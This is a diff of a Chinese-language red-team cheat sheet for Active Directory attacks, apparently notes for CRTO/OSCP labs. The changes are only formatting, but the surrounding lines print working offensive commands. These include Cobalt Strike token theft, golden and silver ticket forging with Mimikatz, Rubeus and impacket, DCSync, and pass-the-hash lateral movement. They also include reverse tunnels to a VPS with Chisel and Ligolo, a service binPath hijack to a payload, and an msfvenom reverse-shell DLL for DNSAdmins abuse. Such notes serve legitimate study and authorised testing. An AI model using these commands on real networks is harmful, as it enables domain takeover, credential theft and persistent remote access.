@@ -99,6 +99,7 @@ beacon> ls \\web.dev.cyberbotic.io\c$
 ```
 
 **OPSEC 优化：**
+
 ```bash
 # 使用真实凭据信息而非随机值
 beacon> execute-assembly Rubeus.exe createnetonly /program:C:\Windows\System32\cmd.exe /domain:DEV /username:bfarmer /password:FakePass
@@ -139,6 +140,7 @@ beacon> rev2self
 ```
 
 **令牌存储（Token Store，CS 4.8+）：**
+
 ```bash
 # 窃取并存储
 beacon> token-store steal <PID>
@@ -435,6 +437,7 @@ beacon> dcsync dev.cyberbotic.io DEV\Administrator
 ### 黄金票据（Golden Ticket）
 
 利用 krbtgt NTLM/AES 哈希伪造 TGT：
+
 ```bash
 # Mimikatz 黄金票据
 mimikatz # kerberos::golden /user:Administrator /domain:dev.cyberbotic.io /sid:S-1-5-21-... /krbtgt:<hash> /id:500 /ptt
@@ -443,6 +446,7 @@ mimikatz # kerberos::golden /user:Administrator /domain:dev.cyberbotic.io /sid:S
 ### 银票（Silver Ticket）
 
 利用服务账户 NTLM 哈希伪造 TGS：
+
 ```bash
 # Impacket 银票
 impacket-ticketer -nthash <ntlm_hash> -domain-sid <sid> -domain <domain> -dc-ip <DC_IP> -spn mssql/ms02.oscp.exam Administrator
@@ -503,7 +507,7 @@ beacon> execute-assembly Rubeus.exe asktgt /user:target_user /domain:target.doma
 ### 信任类型
 
 | TrustType | 方向 | 传递性 |
-| -----------|------|--------|
+| ----------- | ------ | -------- |
 | WINDOWS_ACTIVE_DIRECTORY | 双向（森林内） | 传递 |
 | FOREST_TRANSITIVE | 单向/双向 | 传递 |
 | EXTERNAL | 单向/双向 | 不传递 |
@@ -665,7 +669,7 @@ impacket-psexec <user>:<pass>@<target_ip>
 ### 凭据材料类型与利用方式
 
 | 格式 | 利用方法 |
-| ------|----------|
+| ------ | ---------- |
 | 明文密码 | make_token, runas, evil-winrm, impacket |
 | NTLM Hash | pth, impacket -hashes, xfreerdp /pth |
 | AES256 Hash | Rubeus asktgt (更好的 OPSEC) |
@@ -676,6 +680,7 @@ impacket-psexec <user>:<pass>@<target_ip>
 ### 横向移动方法汇总
 
 **有用户名密码：**
+
 ```bash
 evil-winrm -i <ip> -u <user> -p <pass>
 impacket-wmiexec <user>:<pass>@<ip>
@@ -685,6 +690,7 @@ smbclient //<ip>/<share> -U <user>
 ```
 
 **有 NTLM Hash：**
+
 ```bash
 evil-winrm -i <ip> -u <user> -H <hash>
 impacket-wmiexec -hashes :<hash> <user>@<ip>
@@ -693,6 +699,7 @@ xfreerdp /u:<user> /v:<ip> /pth:<hash> /cert-ignore
 ```
 
 **有 Kerberos 票据：**
+
 ```bash
 export KRB5CCNAME=user.ccache
 proxychains impacket-psexec -k -no-pass <domain>/<user>@<target>
@@ -701,6 +708,7 @@ proxychains impacket-psexec -k -no-pass <domain>/<user>@<target>
 ### 隧道与端口转发
 
 **Chisel：**
+
 ```bash
 # VPS 上（服务端）
 ./chisel server -p 6666 --reverse
@@ -712,6 +720,7 @@ chisel.exe client <VPS>:6666 R:0.0.0.0:33389:192.168.x.x:3389  # RDP 转发
 ```
 
 **Ligolo-ng：**
+
 ```bash
 # 服务端
 sudo ligolo-proxy -selfcert
@@ -728,6 +737,7 @@ ligolo-ng » interface_add_route --name evil-cha --route 192.168.2.0/24
 ```
 
 **netsh 端口转发：**
+
 ```bash
 netsh interface portproxy add v4tov4 listenport=2222 listenaddress=<target_ip> connectport=22 connectaddress=<source_ip>
 ```
@@ -735,12 +745,14 @@ netsh interface portproxy add v4tov4 listenport=2222 listenaddress=<target_ip> c
 ### 特殊用户组权限利用
 
 **Server Operators：**
+
 ```bash
 sc.exe config vss binPath="c:\programdata\payload.exe"
 sc.exe stop vss; sc.exe start vss
 ```
 
 **LAPS_Readers：**
+
 ```bash
 Import-Module .\AdmPwd.PS.psd1
 Find-AdmPwdExtendedRights -identity *
@@ -748,6 +760,7 @@ get-admpwdpassword -computername dc01 | Select password
 ```
 
 **DNS Admins（DLL 劫持）：**
+
 ```bash
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ip> LPORT=8085 -f dll -o shell.dll
 impacket-smbserver share ./
